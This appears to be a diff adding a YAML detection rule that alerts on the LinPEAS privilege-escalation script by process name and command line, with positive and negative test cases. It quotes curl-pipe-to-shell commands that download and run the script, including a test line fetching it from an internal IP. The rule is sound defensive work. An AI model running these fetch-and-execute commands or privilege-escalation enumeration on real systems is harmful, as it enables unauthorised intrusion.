@@ -1,0 +1,45 @@
+id: linpeas
+name: LinPEAS
+category: hacktool
+platform: linux|macos
+summary: Linux/macOS privilege escalation auditing script and static binary from PEASS-ng
+severity: critical
+confidence: official
+action: alert_host
+dc_action: alert_host
+office_action: alert_host
+repo: https://github.com/peass-ng/PEASS-ng
+tags:
+- privilege-escalation
+- discovery
+- linux
+- macos
+first_seen: '2026-12-12'
+last_verified: '2026-12-12'
+indicators:
+  process_names:
+  - value: linpeas*
+    platform: linux|macos
+    evidence_type: source_code
+    source: https://github.com/peass-ng/PEASS-ng/blob/master/linPEAS/README.md#L17
+    evidence_ref: linPEAS/README.md:L17
+    evidence_quote: Just execute `linpeas.sh` in a MacOS system and the **MacPEAS version will be automatically executed**
+  cmdlines:
+  - value: '*linpeas.sh*'
+    platform: linux|macos
+    evidence_type: source_code
+    source: https://github.com/peass-ng/PEASS-ng/blob/master/linPEAS/README.md#L40
+    evidence_ref: linPEAS/README.md:L40
+    evidence_quote: curl -L https://github.com/peass-ng/PEASS-ng/releases/latest/download/linpeas.sh | sh
+tests:
+  positive_process_names:
+  - /tmp/linpeas.sh
+  - /dev/shm/linpeas_linux_amd64
+  negative_process_names:
+  - /bin/sh
+  - /usr/bin/bash
+  positive_cmdlines:
+  - sh /tmp/linpeas.sh -a
+  - curl -s http://10.0.0.1/linpeas.sh | sh
+  negative_cmdlines:
+  - sh /usr/local/bin/deploy.sh
